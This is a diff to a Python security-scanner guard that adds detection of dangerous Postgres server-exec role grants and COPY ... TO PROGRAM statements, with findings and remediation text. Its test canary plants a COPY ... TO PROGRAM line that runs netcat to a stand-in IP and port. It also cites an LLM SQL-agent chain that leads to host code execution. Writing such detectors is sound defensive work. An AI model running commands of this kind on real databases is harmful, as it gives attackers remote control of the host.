@@ -32,6 +32,19 @@ CREATEDB and CREATEROLE as separate red flags, not just SUPERUSER):**
    `postgres`/`postgres` locally is the overwhelmingly common, low-value-signal convention
    for throwaway dev databases, not a production posture decision.
 
+5. `GRANT pg_execute_server_program | pg_read_server_files | pg_write_server_files TO <role>`
+   (`server-exec-role-grant`) and `COPY ... TO|FROM PROGRAM '<cmd>'` (`copy-program`). These
+   three predefined roles let any member run an OS command as the database server user or read
+   and write arbitrary server-side files, which turns a SQL-injection or a compromised app
+   connection into host RCE (the Langroid `SQLChatAgent` `COPY ... TO PROGRAM` chain is the
+   worked example, mined from the ATR rule for it). They are looked for in `.sql` files
+   (migrations included), and in string literals of Python/JS/TS/Go/PHP/Ruby/Java source, so
+   `conn.execute("COPY t TO PROGRAM 'nc ...'")` and an Alembic `op.execute("GRANT ...")` both
+   fire. `postgres` and `supabase_admin` (platform roles that hold these by default) are exempt;
+   `GRANT pg_monitor TO app` and `COPY t TO STDOUT` stay silent. The `pg_read_file()` function
+   family is deliberately not flagged: only a traversal or credential-path argument makes it
+   precise, and that is a different, argument-level check.
+
 **What this guard deliberately does NOT attempt (documented, not silently skipped):** the
 B4 spec's softer half — "flag ABSENCE of a separate migration-only role distinct from the
 app's runtime connection role" — is not implemented. Proving a negative from a partial
@@ -57,6 +70,8 @@ anywhere in a compose file.
 Standards: OWASP:A01 (Broken Access Control — the app operates with more privilege than its
 function requires), SOC2:CC6.3 (least-privilege logical access).
 """
+# security: allow-db-role-privilege-excessive (self-reference: this module's docstring and canary plant
+# quote the GRANT / COPY ... PROGRAM shapes it detects)
 # security: allow-llm-query-engine-execution (self-reference: this docstring's own example DSN,
 # whose connecting user is the bootstrap superuser role, self-triggers
 # llm-query-engine-execution's rce-capable-privilege rule, which looks for exactly that shape
@@ -73,18 +88,27 @@ from agentsec.findings import Finding
 from .base import (
     CanaryPlant,
     Guard,
+    blank_line_comments,
+    comment_dialect_for,
     is_dev_compose_file,
+    is_nonproduct_path,
     is_reference_sql_path,
     iter_files,
     iter_files_named,
     pragma_present,
     read,
     rel,
+    strip_go_comments,
     strip_hash_comments,
+    strip_java_comments,
+    strip_js_comments,
+    strip_php_comments,
+    strip_ruby_comments,
     strip_sql_comments,
 )
 
 _STANDARDS = ["OWASP:A01", "SOC2:CC6.3"]
+_STANDARDS_SERVER_EXEC = ["OWASP:A01", "CWE-250", "CWE-78"]
 
 _SQL_PRAGMA = "security: allow-db-role-privilege-excessive"
 _COMPOSE_PRAGMA = "# security: allow-db-role-privilege-excessive"
@@ -103,6 +127,49 @@ _BUILTIN_EXEMPT_ROLES = frozenset({
 # A role name that looks like a migration-tool role, not the app's runtime connection —
 # see the module docstring's "Migration-tool role exemption" for the documented trade-off.
 _MIGRATION_ROLE_NAME = re.compile(r"migrat", re.I)
+
+
+# Predefined Postgres roles that hand a member OS-command execution / server-file access, and the
+# platform roles that legitimately hold them (a managed provider's bootstrap account).
+_SERVER_EXEC_ROLES = ("pg_execute_server_program", "pg_read_server_files", "pg_write_server_files")
+_SERVER_EXEC_PLATFORM_ROLES = frozenset({"postgres", "supabase_admin"})
+_NON_ROLE_TARGETS = frozenset({"current_user", "current_role", "session_user", "user"})
+
+# `GRANT <role[, role...]> TO <grantee[, grantee...]>`. The two lists are bounded so a long
+# statement cannot trigger quadratic backtracking.
+_GRANT_ROLE = re.compile(
+    r"\bgrant\s+(?P<granted>(?:\"?[\w$]+\"?\s*,\s*){0,8}\"?pg_(?:execute_server_program|read_server_files"
+    r"|write_server_files)\"?(?:\s*,\s*\"?[\w$]+\"?){0,8})\s+to\s+(?P<grantees>[^;]{1,300})",
+    re.I,
+)
+_GRANTEE_TOKEN = re.compile(r"\"?([\w$%{}.:@\-]+)\"?")
+
+# `COPY <table|(query)> TO|FROM PROGRAM <command>`. What follows PROGRAM must be a quote,
+# dollar-quote or a bind/format placeholder, so prose ("copy this to program files") never matches.
+# `{0,500}` bounds the lazy gap (no `;` crossing) against pathological backtracking.
+_COPY_PROGRAM = re.compile(
+    r"\bcopy\b[^;]{0,500}?\b(?:to|from)\s+program\s+(?=\\?[eE]?['\"]|\$|%[LsI]|[:?{])",
+    re.I,
+)
+
+_SERVER_EXEC_CODE_SUFFIXES = (
+    ".py", ".js", ".mjs", ".cjs", ".jsx", ".ts", ".tsx", ".go", ".php", ".rb", ".java",
+)
+
+
+def _strip_code_comments(text: str, suffix: str) -> str:
+    """The file with its comments blanked (length-preserving where the helper is), by language."""
+    if suffix == ".py":
+        return blank_line_comments(text)
+    if suffix == ".rb":
+        return strip_ruby_comments(text)
+    if suffix == ".go":
+        return strip_go_comments(text)
+    if suffix == ".php":
+        return strip_php_comments(text)
+    if suffix == ".java":
+        return strip_java_comments(text)
+    return strip_js_comments(text)
 
 
 def _is_exempt_role(name: str) -> bool:
@@ -151,8 +218,8 @@ _GRANT_ALL = re.compile(
 _ROLE_TOKEN = re.compile(r"\"?([\w$]+)\"?")
 
 # The app's own Postgres connection string uses the literal `postgres` superuser username.
-# Matches `postgres://postgres:...`, `postgresql://postgres:...`, and the SQLAlchemy-style
-# dialect+driver form `postgresql+asyncpg://postgres:...` / `postgresql+psycopg2://postgres:...`.
+# Matches the `postgres` and `postgresql` schemes, plus the SQLAlchemy dialect+driver form
+# (a `+driver` suffix on the scheme), whenever the username part is `postgres`.
 _SUPERUSER_DSN = re.compile(r"postgres(?:ql)?(?:\+\w+)?://postgres:", re.I)
 
 
@@ -177,19 +244,123 @@ class DbRolePrivilegeExcessiveGuard(Guard):
     canary_plant = CanaryPlant(
         files={
             "sql/role_privilege.sql": "ALTER ROLE app_user WITH SUPERUSER;\n",
+            "sql/server_exec_roles.sql": (
+                "GRANT pg_execute_server_program TO app_user;\n"
+                "COPY (SELECT 1) TO PROGRAM 'nc 10.0.0.1 4444';\n"
+            ),
         },
         expects=frozenset({
             "db-role-privilege-excessive/role-superuser",
+            "db-role-privilege-excessive/server-exec-role-grant",
+            "db-role-privilege-excessive/copy-program",
         }),
     )
 
     def applies(self, profile: StackProfile) -> bool:
-        return "sql" in profile.features
+        return "sql" in profile.features or bool(
+            profile.languages & {"sql", "python", "typescript", "javascript", "go", "php"}
+        )
 
     def run(self, root: Path, profile: StackProfile) -> list[Finding]:
         out: list[Finding] = []
-        out.extend(self._scan_sql(root, profile))
-        out.extend(self._scan_compose(root))
+        # applies() is wider than the "sql" feature so server-exec roles in code strings are seen in
+        # repos without .sql files; the SQL-role and compose rules keep their original "sql" gate.
+        if "sql" in profile.features:
+            out.extend(self._scan_sql(root, profile))
+            out.extend(self._scan_compose(root))
+        out.extend(self._scan_server_exec(root, profile))
+        return out
+
+    # -- server-side exec/file roles and COPY ... PROGRAM, in .sql and in code string literals ----
+
+    def _scan_server_exec(self, root: Path, profile: StackProfile) -> list[Finding]:
+        out: list[Finding] = []
+        seen: set[Path] = set()
+        for f in iter_files(root, (".sql", *_SERVER_EXEC_CODE_SUFFIXES)):
+            if f in seen:
+                continue
+            seen.add(f)
+            rel_path = rel(root, f)
+            suffix = f.suffix.lower()
+            if suffix == ".sql":
+                if is_reference_sql_path(rel_path):
+                    continue
+            elif is_nonproduct_path(rel_path, profile.archive_segments, credential_scan=True):
+                continue  # tests/fixtures/examples stay out; migration trees stay in
+            raw = read(f)
+            low = raw.lower()
+            if "program" not in low and "pg_" not in low:
+                continue
+            if "copy" not in low and "server_" not in low:
+                continue
+            if pragma_present(_SQL_PRAGMA, raw, dialect=comment_dialect_for(f)):
+                continue
+            text = strip_sql_comments(raw, blank=True) if suffix == ".sql" else _strip_code_comments(raw, suffix)
+            out.extend(self._server_exec_findings(text, rel_path))
+        return out
+
+    def _server_exec_findings(self, text: str, location: str) -> list[Finding]:
+        out: list[Finding] = []
+        for m in _GRANT_ROLE.finditer(text):
+            grantees = [
+                g.group(1) for g in _GRANTEE_TOKEN.finditer(re.split(r"\bwith\b", m.group("grantees"), maxsplit=1, flags=re.I)[0])
+            ]
+            targets = [
+                g for g in grantees
+                if g.lower() not in _SERVER_EXEC_PLATFORM_ROLES and g.lower() not in _NON_ROLE_TARGETS
+            ]
+            if not targets:
+                continue
+            granted = [
+                r for r in _SERVER_EXEC_ROLES if r in m.group("granted").lower()
+            ]
+            lineno = text[: m.start()].count("\n") + 1
+            out.append(Finding(
+                check_id=self.id,
+                severity="high",
+                title=self.title,
+                location=f"{location}:{lineno}",
+                message=(
+                    f"`{', '.join(granted)}` is granted to `{targets[0]}`. These predefined roles "
+                    "let a member run operating-system commands as the database server user "
+                    "(`pg_execute_server_program`, via `COPY ... PROGRAM`) or read/write arbitrary "
+                    "files on the database host (`pg_read_server_files`, `pg_write_server_files`). "
+                    "If this role is the application's own connection, one SQL injection or "
+                    "compromised app becomes host-level code execution."
+                ),
+                remediation=(
+                    "Do not grant the server-side exec/file roles to an application role. Keep "
+                    "them with the platform admin account, and move file import/export to the "
+                    "client side (`COPY ... FROM STDIN` / `TO STDOUT`) or to object storage. "
+                    "Reviewed and intentional? suppress with "
+                    "`-- security: allow-db-role-privilege-excessive`."
+                ),
+                rule="db-role-privilege-excessive/server-exec-role-grant",
+                standards=list(_STANDARDS_SERVER_EXEC),
+            ))
+        for m in _COPY_PROGRAM.finditer(text):
+            lineno = text[: m.start()].count("\n") + 1
+            out.append(Finding(
+                check_id=self.id,
+                severity="high",
+                title=self.title,
+                location=f"{location}:{lineno}",
+                message=(
+                    "`COPY ... TO|FROM PROGRAM` makes the database server execute an operating-"
+                    "system command. In application code or a migration this is a direct host-"
+                    "RCE primitive: if any part of the command or the surrounding SQL is "
+                    "influenced by user or model input (the Langroid `SQLChatAgent` chain), the "
+                    "attacker owns the database host."
+                ),
+                remediation=(
+                    "Remove `PROGRAM`. Use `COPY ... TO STDOUT` / `FROM STDIN` through the driver "
+                    "(`copy_expert`, `copy_from`, `pgx.CopyFrom`) so the client, not the server, "
+                    "handles the data. Reviewed and intentional? suppress with "
+                    "`-- security: allow-db-role-privilege-excessive`."
+                ),
+                rule="db-role-privilege-excessive/copy-program",
+                standards=list(_STANDARDS_SERVER_EXEC),
+            ))
         return out
 
     # -- SQL: role attributes, schema ownership, broad grants -------------------------------
